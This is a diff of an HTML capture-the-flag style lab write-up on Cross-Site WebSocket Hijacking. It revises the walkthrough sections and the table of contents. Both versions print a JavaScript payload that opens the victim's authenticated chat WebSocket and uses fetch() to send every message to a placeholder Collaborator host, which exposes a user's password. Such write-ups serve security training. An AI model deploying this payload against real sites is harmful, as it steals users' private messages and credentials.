@@ -454,41 +454,69 @@
 <p><img alt="Evidence 1 — Lab 33: Cross-Site WebSocket Hijacking" src="../images/Pasted%20image%2020261223201902.png" /></p>
 <h3 id="attack-chain-summary">Attack Chain Summary</h3>
 <ol>
-<li><strong>WebSocket Handshake Inspection</strong>: Tested the Live Chat feature and inspected the <code>GET /chat</code> WebSocket upgrade request, confirming authentication relied exclusively on the <code>session</code> cookie with no anti-CSRF token.</li>
-<li><strong>Client Script Analysis</strong>: Reviewed <code>/resources/js/chat.js</code> to confirm the client initiates <code>new WebSocket(...)</code> and sends <code>"READY"</code> to retrieve historical chat messages.</li>
-<li><strong>Exploit Payload Delivery</strong>: Hosted an HTML/JavaScript payload on the exploit server that opens <code>wss://&lt;TARGET_HOST&gt;/chat</code>, sends <code>"READY"</code>, and exfiltrates all incoming messages to <code>&lt;COLLABORATOR_DOMAIN&gt;.oastify.com</code>.</li>
-<li><strong>Credential Exfiltration &amp; Login</strong>: Delivered the exploit to the victim, retrieved the victim's chat transcript containing <code>carlos</code>'s password from Burp Collaborator, and authenticated as <code>carlos</code>.</li>
+<li><strong>WebSocket Discovery &amp; Handshake Testing</strong>: Accessed the target web server, tested the Live Chat feature, and verified that replacing/reusing only the <code>session</code> cookie replays the chat history—confirming vulnerability to Cross-Site WebSocket Hijacking (CSWSH).</li>
+<li><strong>Client Script Analysis (<code>chat.js</code>)</strong>: Inspected <code>openWebSocket()</code> in browser debugger to confirm the client sends <code>"READY"</code> on <code>onopen</code> to retrieve chat history.</li>
+<li><strong>Exploit Payload Delivery</strong>: Hosted an HTML/JavaScript CSWSH payload on the exploit server that connects to <code>wss://&lt;TARGET_HOST&gt;/chat</code>, sends <code>"READY"</code>, and exfiltrates received messages to <code>&lt;COLLABORATOR_DOMAIN&gt;.oastify.com</code>.</li>
+<li><strong>Credential Exfiltration &amp; Login</strong>: Captured the victim's chat transcript in Burp Collaborator, extracted <code>carlos</code>'s password, and authenticated as <code>carlos</code>.</li>
 </ol>
 <hr />
 <h2 id="2-vulnerability-background">2. Vulnerability Background</h2>
 <p><strong>Cross-Site WebSocket Hijacking (CSWSH)</strong> is a Cross-Site Request Forgery (CSRF) vulnerability targeting WebSocket handshakes. Because browsers automatically attach cookies—including session cookies—to cross-origin WebSocket upgrade requests (<code>GET /chat</code> with <code>Upgrade: websocket</code>), failing to validate the <code>Origin</code> header or require an unpredictable CSRF token allows a malicious third-party page to establish a two-way authenticated WebSocket channel as the victim and read sensitive messages.</p>
 <hr />
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
-<h3 id="31-analyzing-the-websocket-handshake-amp-chatjs">3.1 Analyzing the WebSocket Handshake &amp; <code>chat.js</code></h3>
-<p>We accessed the Live Chat page, sent a test message, and reviewed the WebSocket upgrade request in Burp Suite. The handshake authenticated solely via the <code>session</code> cookie and lacked any CSRF token or <code>Origin</code> enforcement. Inspecting <code>chat.js</code> (<code>openWebSocket()</code>) showed the client opens <code>wss://&lt;TARGET_HOST&gt;/chat</code> and sends <code>"READY"</code> to fetch prior chat history.</p>
+<h3 id="31-accessing-the-web-server-amp-inspecting-the-live-chat-websocket">3.1 Accessing the Web Server &amp; Inspecting the Live Chat WebSocket</h3>
+<p>We began by accessing the target web server in the browser.</p>
 <p><img alt="Evidence 2 — Lab 33: Cross-Site WebSocket Hijacking" src="../images/Pasted%20image%2020261230212852.png" /></p>
+<p>Next, we tested the <strong>Live Chat</strong> feature and inspected Burp Suite's WebSockets history, confirming that chat messages are transmitted over a WebSocket connection.</p>
 <p><img alt="Evidence 3 — Lab 33: Cross-Site WebSocket Hijacking" src="../images/Pasted%20image%2020261230213118.png" /></p>
-<h3 id="32-crafting-amp-hosting-the-cswsh-exploit">3.2 Crafting &amp; Hosting the CSWSH Exploit</h3>
-<p>On the exploit server, we hosted an HTML page that initiates a cross-site WebSocket connection to <code>wss://&lt;TARGET_HOST&gt;/chat</code> in the victim's browser, sends <code>"READY"</code> on <code>onopen</code>, and forwards every received message to our Burp Collaborator server:</p>
-<p><img alt="Evidence 4 — Lab 33: Cross-Site WebSocket Hijacking" src="../images/Pasted%20image%2020261230215947.png" /></p>
-<pre><code class="language-html">&lt;script&gt;
-  var ws = new WebSocket('wss://&lt;TARGET_HOST&gt;/chat');
-  ws.onopen = function() {
-    ws.send(&quot;READY&quot;);
-  };
-  ws.onmessage = function(event) {
-    fetch('https://&lt;COLLABORATOR_DOMAIN&gt;.oastify.com', {
-      method: 'POST',
-      mode: 'no-cors',
-      body: event.data
+<p>By testing session cookies across requests, we observed that restoring only the <code>session</code> cookie immediately allowed access to the live chat history—confirming that the WebSocket handshake validates only the session cookie without an anti-CSRF token or <code>Origin</code> check, making it vulnerable to <strong>CSWSH</strong>.</p>
+<h3 id="32-inspecting-chatjs-amp-crafting-the-cswsh-exploit">3.2 Inspecting <code>chat.js</code> &amp; Crafting the CSWSH Exploit</h3>
+<p>Inspecting <code>openWebSocket()</code> in <code>chat.js</code> via the browser debugger showed how the client initializes the WebSocket and requests chat history by sending <code>"READY"</code> on <code>onopen</code>:</p>
+<pre><code class="language-javascript">function openWebSocket() {
+    return new Promise(res =&gt; {
+        if (webSocket) {
+            res(webSocket);
+            return;
+        }
+
+        let newWebSocket = new WebSocket(chatForm.getAttribute(&quot;action&quot;));
+
+        newWebSocket.onopen = function (evt) {
+            writeMessage(&quot;system&quot;, &quot;System:&quot;, &quot;No chat history on record&quot;);
+            newWebSocket.send(&quot;READY&quot;);
+            res(newWebSocket);
+        }
+
+        newWebSocket.onmessage = function (evt) {
+            var message = evt.data;
+            ...
+        };
     });
-  };
+}
+</code></pre>
+<p>Based on this logic, we crafted an exploit script that opens a WebSocket to <code>wss://&lt;TARGET_HOST&gt;/chat</code>, sends <code>"READY"</code> upon connection, and forwards every incoming <code>onmessage</code> payload to our Burp Collaborator domain via <code>fetch()</code>:</p>
+<pre><code class="language-html">&lt;script&gt;
+var newWebSocket = new WebSocket('wss://&lt;TARGET_HOST&gt;/chat');
+newWebSocket.onopen = function (evt) {
+    newWebSocket.send(&quot;READY&quot;);
+};
+newWebSocket.onmessage = function (evt) {
+    var message = evt.data;
+    fetch('https://&lt;COLLABORATOR_DOMAIN&gt;.oastify.com',
+        {method: 'POST', body: message, mode: 'no-cors'});
+};
 &lt;/script&gt;
 </code></pre>
+<p>We placed this payload into the <strong>Exploit Server</strong> and delivered it to the victim.</p>
+<p><img alt="Evidence 4 — Lab 33: Cross-Site WebSocket Hijacking" src="../images/Pasted%20image%2020261230215947.png" /></p>
 <h3 id="33-exfiltrating-chat-history-amp-compromising-carlos">3.3 Exfiltrating Chat History &amp; Compromising <code>carlos</code></h3>
-<p>After delivering the exploit to the victim, we polled Burp Collaborator and captured the HTTP POST callbacks containing the victim's full chat transcript, which disclosed <code>carlos</code>'s password in plaintext. We then logged in as <code>carlos</code> to verify account compromise.</p>
+<p>Polling <strong>Burp Collaborator</strong> confirmed successful exfiltration of the victim's chat messages, including <code>{"user":"You","content":"I forgot my password"}</code>:</p>
 <p><img alt="Evidence 5 — Lab 33: Cross-Site WebSocket Hijacking" src="../images/Pasted%20image%2020261230220153.png" /></p>
+<p>Scrolling further down the captured Collaborator HTTP requests revealed the reply containing <code>carlos</code>'s plaintext password:</p>
 <p><img alt="Evidence 6 — Lab 33: Cross-Site WebSocket Hijacking" src="../images/Pasted%20image%2020261230220309.png" /></p>
+<pre><code class="language-json">{&quot;user&quot;:&quot;Hal Pline&quot;,&quot;content&quot;:&quot;No problem carlos, it&amp;apos;s &lt;REDACTED_PASSWORD&gt;&quot;}
+</code></pre>
+<p>Finally, we logged into the application using <code>carlos</code>'s recovered credentials to confirm account compromise.</p>
 <p><img alt="Evidence 7 — Lab 33: Cross-Site WebSocket Hijacking" src="../images/Pasted%20image%2020261230220352.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
@@ -541,8 +569,8 @@
     <li style="padding-left: 12px; font-size: 12.5px;"><a href="#attack-chain-summary" class="toc-link">Attack Chain Summary</a></li>
     <li><a href="#2-vulnerability-background" class="toc-link">2. Vulnerability Background</a></li>
     <li><a href="#3-exploitation-walkthrough" class="toc-link">3. Exploitation Walkthrough</a></li>
-    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#31-analyzing-the-websocket-handshake-amp-chatjs" class="toc-link">3.1 Analyzing the WebSocket Handshake &amp; chat.js</a></li>
-    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#32-crafting-amp-hosting-the-cswsh-exploit" class="toc-link">3.2 Crafting &amp; Hosting the CSWSH Exploit</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#31-accessing-the-web-server-amp-inspecting-the-live-chat-websocket" class="toc-link">3.1 Accessing the Web Server &amp; Inspecting the Live Chat WebSocket</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#32-inspecting-chatjs-amp-crafting-the-cswsh-exploit" class="toc-link">3.2 Inspecting chat.js &amp; Crafting the CSWSH Exploit</a></li>
     <li style="padding-left: 12px; font-size: 12.5px;"><a href="#33-exfiltrating-chat-history-amp-compromising-carlos" class="toc-link">3.3 Exfiltrating Chat History &amp; Compromising carlos</a></li>
     <li><a href="#4-business-impact-amp-risk-assessment" class="toc-link">4. Business Impact &amp; Risk Assessment</a></li>
     <li><a href="#5-remediation-amp-security-controls" class="toc-link">5. Remediation &amp; Security Controls</a></li>
